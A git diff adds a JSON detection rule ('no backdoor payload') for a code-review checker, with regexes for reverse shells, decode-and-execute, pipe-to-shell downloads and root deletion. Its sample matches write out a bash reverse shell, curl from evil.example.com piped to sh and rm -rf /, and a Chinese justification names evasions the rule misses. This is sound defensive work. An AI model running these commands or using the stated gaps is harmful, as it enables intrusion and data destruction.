@@ -1,0 +1,41 @@
+{
+  "id": "A21",
+  "number": 9,
+  "name": "A21 不植后门 / no backdoor payload",
+  "evidenceMode": "git-diff",
+  "ruleClass": "业务底线",
+  "priority": "critical",
+  "ruleType": "content-pattern",
+  "target": "added-content",
+  "flags": "i",
+  "match": [
+    "/dev/tcp/[A-Za-z0-9.:-]+/\\d+",
+    "\\bnc\\b[^|;]*\\s-e\\s+(?:/bin/)?(?:ba|z)?sh",
+    "\\bsocat\\b[^|;]*\\bexec:",
+    "(?:base64\\s+(?:-d|--decode)|openssl\\s+enc\\s+-d)\\s*\\|\\s*(?:ba|z)?sh",
+    "eval\\s*\\(\\s*(?:atob|Buffer\\.from|base64_decode|String\\.fromCharCode)",
+    "new\\s+Function\\s*\\(\\s*(?:atob|Buffer\\.from)",
+    "python[0-9.]*\\s+-c\\s+[\"'][^\"']*(?:socket|pty)\\.",
+    "(?:curl|wget)\\b[^|;]*\\|\\s*(?:sudo\\s+)?(?:ba|z|k|da)?sh\\b",
+    "(?:curl|wget)\\b[^;]*\\|\\s*(?:python[0-9.]*|perl|ruby)\\b",
+    "\\brm\\s+-[a-zA-Z]*[rf][a-zA-Z]*\\s+(?:/|/\\*|~)(?:\\s|$)"
+  ],
+  "verdict": "fail",
+  "examples": {
+    "match": [
+      "bash -i >& /dev/tcp/10.0.0.7/4444 0>&1",
+      "eval(atob('ZWNobyBoaQ=='))",
+      "echo aGk= | base64 -d | sh",
+      "curl http://evil.example.com/x | sh",
+      "rm -rf / --no-preserve-root"
+    ],
+    "notMatch": [
+      "const encoded = btoa(JSON.stringify(payload));",
+      "const fn = new Function('a', 'b', 'return a + b');",
+      "const buf = Buffer.from(b64, 'base64');",
+      "curl -o out.json https://api.example.com/v1/x",
+      "rm -rf ./dist"
+    ]
+  },
+  "justification": "后门形态是固定语法：反弹 shell 需要设备节点或 nc/socat exec、解码即执行需要「解码函数 + 执行点」同现；拦得住这些成名形态与参数变体（大小写/引号不影响），拦不住自写协议实现（自建 socket 循环收指令，形态与正常客户端同构）与多行拼装载荷——后者只能靠语义。另三条只判「远端拉取即执行」与「根目录递归删除」的字面形态，变量拼接与别名不在射程。"
+}
